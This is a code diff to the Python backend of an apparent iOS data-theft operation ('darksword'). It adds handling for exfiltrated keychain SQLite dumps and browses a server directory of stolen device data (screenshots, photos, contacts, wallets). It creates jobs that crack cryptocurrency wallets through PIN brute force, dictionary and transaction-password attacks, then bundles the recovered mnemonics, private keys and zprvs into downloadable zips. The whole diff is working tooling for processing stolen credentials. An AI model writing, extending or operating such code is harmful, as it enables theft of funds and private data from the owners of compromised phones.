@@ -10,6 +10,8 @@
 
 每个任务用独立子进程跑（进程组隔离，可整组 kill 取消），并发上限可配。
 """
+import base64
+import io
 import json
 import os
 import re
@@ -19,12 +21,14 @@ import subprocess
 import threading
 import time
 import uuid
+import zipfile
 from pathlib import Path
 
 WAR_DIR = Path(os.getenv("WAR_DIR") or "/opt/darksword/war")
 CRACK_DIR = WAR_DIR / "crack"
 JOBS_DIR = WAR_DIR / "jobs"
 DICT_PATH = WAR_DIR / "dict.txt"
+EXFIL_ROOT = Path(os.getenv("WAR_EXFIL_ROOT") or "/opt/darksword/backend/exfil")
 PYBIN = os.getenv("WAR_PYBIN") or "/opt/darksword/venv/bin/python"
 MAX_CONCURRENT = int(os.getenv("WAR_MAX_CONCURRENT") or 2)
 MAX_UPLOAD = int(os.getenv("WAR_MAX_UPLOAD") or 64 * 1024 * 1024)
@@ -164,6 +168,95 @@ def _load_json_text(text):
     return None
 
 
+def _sqlite_keychain_payload(raw):
+    """Convert a raw iOS keychain-2.db (SQLite) into the war payload shape."""
+    import sqlite3, tempfile
+    if not raw.startswith(b"SQLite format 3\x00"):
+        return None
+    fd, path = tempfile.mkstemp(suffix=".db")
+    try:
+        os.write(fd, raw)
+        os.close(fd)
+        fd = None
+        con = sqlite3.connect(path)
+        con.row_factory = sqlite3.Row
+        names = [r[0] for r in con.execute("select name from sqlite_master where type='table'")]
+        if not any(t in names for t in ("genp", "inet", "keys", "cert")):
+            con.close()
+            return None
+        tables = {}
+        for t in ("genp", "inet", "keys", "cert"):
+            if t not in names:
+                continue
+            rows = []
+            for row in con.execute("select * from %s" % t):
+                d = dict(row)
+                item = {"rowid": d.get("rowid"), "_table": t}
+                for src, dst in (("svce", "service"), ("acct", "account"),
+                                 ("agrp", "accessGroup"), ("data", "dataHex"),
+                                 ("pdmn", "protectionClass"), ("labl", "label")):
+                    v = d.get(src)
+                    if isinstance(v, (bytes, bytearray, memoryview)):
+                        v = bytes(v)
+                        if dst == "dataHex":
+                            item[dst] = v.hex()
+                        else:
+                            item[dst] = v.decode("utf-8", "replace")
+                    elif v is not None:
+                        item[dst] = v
+                rows.append(item)
+            tables[t] = {"count": len(rows), "items": rows}
+        con.close()
+        return {"keychain": {"tables": tables, "wallets": {}}, "sandbox": {}}
+    except Exception:
+        return None
+    finally:
+        if fd is not None:
+            os.close(fd)
+        try:
+            os.unlink(path)
+        except OSError:
+            pass
+
+
+def _count_keychain_items(payload):
+    """Number of keychain rows; supports both list and {tables:{t:{items:[]}}} shapes."""
+    kc = payload.get("keychain")
+    if isinstance(kc, list):
+        return len(kc)
+    if isinstance(kc, dict):
+        total = 0
+        tables = kc.get("tables") or {}
+        if isinstance(tables, dict):
+            for t in tables.values():
+                if isinstance(t, dict):
+                    items = t.get("items")
+                    total += len(items) if isinstance(items, list) else 0
+        if not total:
+            wallets = kc.get("wallets") or {}
+            if isinstance(wallets, dict):
+                for w in wallets.values():
+                    if isinstance(w, dict):
+                        items = w.get("items")
+                        total += len(items) if isinstance(items, list) else 0
+        return total
+    return 0
+
+
+def _coerce_payload(raw):
+    """Any exfil file -> war payload dict. JSON passthrough, keychain SQLite conversion, else empty envelope."""
+    try:
+        obj = _load_json_text(raw.decode("utf-8", errors="replace"))
+    except Exception:
+        obj = None
+    if isinstance(obj, dict) and (obj.get("keychain") or obj.get("sandbox")):
+        return obj
+    p = _sqlite_keychain_payload(raw)
+    if p is not None:
+        return p
+    return {"keychain": {"tables": {}, "wallets": {}}, "sandbox": {}}
+
+
 def _sniff_device(obj):
     """回传 JSON 自带的设备标识（真实字段，不强造）。"""
     if not isinstance(obj, dict):
@@ -173,6 +266,180 @@ def _sniff_device(obj):
         if isinstance(v, str) and v.strip():
             return v.strip()
     return ""
+
+
+def _safe_exfil_path(rel_path=""):
+    """Resolve a path under EXFIL_ROOT; reject traversal and symlink escapes."""
+    root = EXFIL_ROOT.resolve()
+    rel = str(rel_path or "").strip().replace("\\", "/").lstrip("/")
+    if rel in (".", "./"):
+        rel = ""
+    target = (root / rel).resolve()
+    if target != root and root not in target.parents:
+        raise ValueError("路径越界")
+    return target
+
+
+_LOG_CATEGORIES = {
+    "core", "core_err", "core_list", "core_test", "core_linux_test",
+    "command", "screenshot", "photo", "wallet", "game",
+}
+
+
+def _is_log_or_error_file(path, name):
+    """True for exfil log/error outputs that are not useful payload data."""
+    m = re.match(r"^(?:ios|dev)-[0-9a-f]+_(.+?)_\d{8}_\d{6}(?:_\d+)?\.[^.]+$", name)
+    category = m.group(1) if m else ""
+    if category in _LOG_CATEGORIES:
+        return True
+    try:
+        with open(path, "rb") as fh:
+            head = fh.read(512)
+    except OSError:
+        return True
+    if not head.strip():
+        return True
+    text = head.decode("utf-8", "replace").lstrip()
+    if text.startswith(("[ERROR]", "[EMPTY]", "ERR ", "UNREADABLE")):
+        return True
+    if text.strip() == "[]":
+        return True
+    if text.startswith((
+        "uploaded contacts:", "Keychain dump complete", "hello",
+        "screenshot uploaded", "All wallets scanned", "## # Host Database #", ".;..",
+    )):
+        return True
+    if re.match(r"^core\b", text):
+        return True
+    return False
+
+
+def list_server_files(rel_path="", include_logs=False):
+    """List the exfil data root (or a subdirectory) for the server-side picker."""
+    root = EXFIL_ROOT.resolve()
+    if not root.is_dir():
+        raise LookupError("回传数据目录不存在")
+    target = _safe_exfil_path(rel_path)
+    if not target.exists():
+        raise LookupError("目录不存在")
+    if not target.is_dir():
+        raise ValueError("不是目录")
+    entries = []
+    hidden = 0
+    for child in target.iterdir():
+        try:
+            st = child.stat()
+        except OSError:
+            continue
+        is_dir = child.is_dir()
+        # 回传文件全部列出，不再隐藏日志/错误文件，任何文件都可选可解密
+        entries.append({
+            "name": child.name,
+            "path": child.relative_to(root).as_posix(),
+            "type": "dir" if is_dir else "file",
+            "size": 0 if is_dir else st.st_size,
+            "mtime": st.st_mtime,
+        })
+    entries.sort(key=lambda e: (0 if e["type"] == "dir" else 1, -e["mtime"], e["name"]))
+    return {
+        "root": str(root),
+        "path": target.relative_to(root).as_posix() if target != root else "",
+        "entries": entries,
+        "total": len(entries),
+        "hidden": hidden,
+    }
+
+
+def create_job_from_server_file(body):
+    """Create a normal war job from a file under the exfil data root."""
+    rel = str(body.get("path") or "").strip()
+    if not rel:
+        raise ValueError("请选择服务器文件")
+    target = _safe_exfil_path(rel)
+    if not target.is_file():
+        raise ValueError("请选择文件")
+    size = target.stat().st_size
+    if size <= 0:
+        raise ValueError("文件为空")
+    if size > MAX_UPLOAD:
+        raise ValueError("文件超过 %d MB 上限" % (MAX_UPLOAD // 1024 // 1024))
+    raw = target.read_bytes()
+    name = str(body.get("name") or "").strip() or os.path.splitext(target.name)[0]
+    return create_job({
+        "name": name[:80],
+        "filename": target.name,
+        "content": base64.b64encode(raw).decode("ascii"),
+        "encoding": "base64",
+        "deep": bool(body.get("deep")),
+    })
+
+
+def job_zip(job_id):
+    """Build a zip with the decrypted secrets, summary, log and original input."""
+    meta = _read_meta(job_id)
+    if not meta:
+        raise LookupError("任务不存在")
+    with _lock:
+        _supervise_once()
+    meta = _read_meta(job_id) or meta
+    if meta.get("status") != "done":
+        raise ValueError("任务尚未完成（%s）" % STATUS_TEXT.get(meta.get("status"), meta.get("status")))
+    detail = job_detail(job_id)
+    jdir = _job_dir(job_id)
+    result = None
+    for f in jdir.glob("decrypted_*.json"):
+        try:
+            result = json.loads(f.read_text(encoding="utf-8"))
+            break
+        except Exception:
+            continue
+    lines = []
+    lines.append("任务: %s" % (meta.get("name") or ""))
+    lines.append("任务 ID: %s" % job_id)
+    lines.append("来源文件: %s" % (meta.get("file") or ""))
+    lines.append("设备: %s" % (meta.get("device_uuid") or "—"))
+    lines.append("状态: %s" % STATUS_TEXT.get(meta.get("status"), meta.get("status")))
+    counts = meta.get("counts") or {}
+    lines.append("解出: %s 助记词 / %s 私钥 / %s zprv" % (
+        counts.get("mnemonics", 0), counts.get("privateKeys", 0), counts.get("zprvs", 0)))
+    lines.append("")
+    lines.append("分层命中:")
+    layers = detail.get("layers") or {}
+    for layer, label in (("direct", "第一层 无密码直解"), ("pin", "第二层 PIN 穷举"),
+                         ("dict", "第三层 字典"), ("tp_brute", "第四层 TP 交易密码")):
+        hits = layers.get(layer) or {}
+        if not hits:
+            continue
+        for wallet, info in hits.items():
+            pw = info.get("password")
+            lines.append("  %s: %s%s" % (label, wallet, ("（密码 %s）" % pw) if pw else ""))
+    lines.append("")
+    for w in detail.get("results") or []:
+        lines.append("=" * 64)
+        lines.append("钱包: %s" % w.get("wallet"))
+        for m in w.get("mnemonics") or []:
+            lines.append("助记词: %s" % (m.get("mnemonic") or ""))
+        for p in w.get("privateKeys") or []:
+            lines.append("私钥: %s" % (p.get("privateKey") or p.get("private_key") or ""))
+        for z in w.get("zprvs") or []:
+            lines.append("zprv: %s" % (z.get("zprv") or ""))
+    summary = "\n".join(lines) + "\n"
+    try:
+        (jdir / "summary.txt").write_text(summary, encoding="utf-8")
+    except OSError:
+        pass
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+        zf.writestr("summary.txt", summary)
+        if result is not None:
+            zf.writestr("decrypted.json", json.dumps(result, ensure_ascii=False, indent=2))
+        log_path = jdir / "run.log"
+        if log_path.exists():
+            zf.writestr("run.log", log_path.read_text(encoding="utf-8", errors="replace"))
+        input_path = jdir / (meta.get("file") or "")
+        if input_path.is_file():
+            zf.write(input_path, arcname="input/" + input_path.name)
+    return buf.getvalue(), "war_%s.zip" % job_id
 
 
 def _count_items(entry):
@@ -206,10 +473,16 @@ def create_job(body):
 
     text = raw.decode("utf-8", errors="replace")
     payload = _load_json_text(text)
-    if payload is None:
-        raise ValueError("回传数据不是可解析的 JSON（需要 keychain dump 原文）")
-    if not isinstance(payload, dict) or not (payload.get("keychain") or payload.get("sandbox")):
-        raise ValueError("JSON 里没有 keychain / sandbox 字段，不是回传数据")
+    original_raw = None
+    original_name = None
+    if not (isinstance(payload, dict) and (payload.get("keychain") or payload.get("sandbox"))):
+        original_raw = raw
+        original_name = str(body.get("filename") or "war_payload")
+        payload = _coerce_payload(raw)
+        raw = json.dumps(payload, ensure_ascii=False).encode("utf-8")
+        base = os.path.splitext(str(body.get("filename") or "war_payload"))[0] or "war_payload"
+        body = dict(body)
+        body["filename"] = base + ".json"
 
     _ensure_dirs()
     job_id = time.strftime("%Y%m%d-%H%M%S") + "-" + uuid.uuid4().hex[:6]
@@ -224,6 +497,11 @@ def create_job(body):
     if not filename.lower().endswith((".json", ".bin", ".txt")):
         filename += ".json"
     (jdir / filename).write_bytes(raw)
+    if original_raw is not None and original_name:
+        try:
+            (jdir / ("original_" + _safe_name(original_name))).write_bytes(original_raw)
+        except OSError:
+            pass
 
     for src in SRC_FILES:
         s = CRACK_DIR / src
@@ -248,7 +526,7 @@ def create_job(body):
         "size": len(raw),
         "device_uuid": device,
         "command_id": str(payload.get("command_id") or ""),
-        "keychain_items": len(payload.get("keychain") or []),
+        "keychain_items": _count_keychain_items(payload),
         "sandbox_apps": sorted(merged.keys()),
         "status": "queued",
         "deep": bool(body.get("deep")),
@@ -490,6 +768,85 @@ def list_jobs(params):
         "zprvs": sum(int(i["counts"].get("zprvs") or 0) for i in items),
     }
     return {"list": page_items, "total": total, "page": page, "size": size, "stats": stats}
+
+
+_PREVIEW_TEXT_MAX = 200000
+_PREVIEW_IMAGE_EXT = {".png": "image/png", ".jpg": "image/jpeg", ".jpeg": "image/jpeg",
+                      ".gif": "image/gif", ".webp": "image/webp", ".bmp": "image/bmp",
+                      ".heic": "image/heic", ".heif": "image/heif"}
+
+
+def _job_files(job_id):
+    """Files that end up in the result zip: [(arcname, Path)]."""
+    meta = _read_meta(job_id)
+    if not meta:
+        raise LookupError("任务不存在")
+    jdir = _job_dir(job_id)
+    files = []
+    files.append(("summary.txt", jdir / "summary.txt"))
+    for f in sorted(jdir.glob("decrypted_*.json")):
+        files.append(("decrypted.json", f))
+    files.append(("run.log", jdir / "run.log"))
+    inp = jdir / (meta.get("file") or "")
+    if inp.is_file():
+        files.append(("input/" + inp.name, inp))
+    for f in sorted(jdir.glob("original_*")):
+        if f.is_file():
+            files.append(("original/" + f.name[len("original_"):], f))
+    return meta, [(n, p) for n, p in files if p.is_file()]
+
+
+def job_preview(job_id):
+    """Text/image contents of the result files for inline display in the panel."""
+    meta = _read_meta(job_id)
+    if meta and meta.get("status") == "done":
+        jdir0 = _job_dir(job_id)
+        if not (jdir0 / "summary.txt").exists():
+            try:
+                job_zip(job_id)
+            except Exception:
+                pass
+    meta, files = _job_files(job_id)
+    out = []
+    for name, path in files:
+        try:
+            raw = path.read_bytes()
+        except OSError:
+            continue
+        ext = os.path.splitext(name)[1].lower()
+        item = {"name": name, "size": len(raw), "type": "skip"}
+        if ext not in _PREVIEW_IMAGE_EXT:
+            if raw[:8] == b"\x89PNG\r\n\x1a\n":
+                ext = ".png"
+            elif raw[:3] == b"\xff\xd8\xff":
+                ext = ".jpg"
+            elif raw[4:8] == b"ftyp":
+                ext = ".heic"
+            elif raw[:3] == b"GIF":
+                ext = ".gif"
+        if ext in _PREVIEW_IMAGE_EXT:
+            item["type"] = "image"
+            item["mime"] = _PREVIEW_IMAGE_EXT[ext]
+            item["data"] = base64.b64encode(raw).decode("ascii")
+        else:
+            try:
+                text = raw.decode("utf-8")
+                item["type"] = "text"
+                item["text"] = text[:_PREVIEW_TEXT_MAX]
+                item["truncated"] = len(text) > _PREVIEW_TEXT_MAX
+            except UnicodeDecodeError:
+                item["type"] = "skip"
+        out.append(item)
+    return {"job_id": job_id, "file": meta.get("file"), "files": out}
+
+
+def job_file(job_id, name):
+    """Raw bytes of one result file (for image / download)."""
+    _meta, files = _job_files(job_id)
+    for n, p in files:
+        if n == name:
+            return p.read_bytes(), os.path.basename(n), p
+    raise LookupError("文件不存在")
 
 
 def job_detail(job_id):
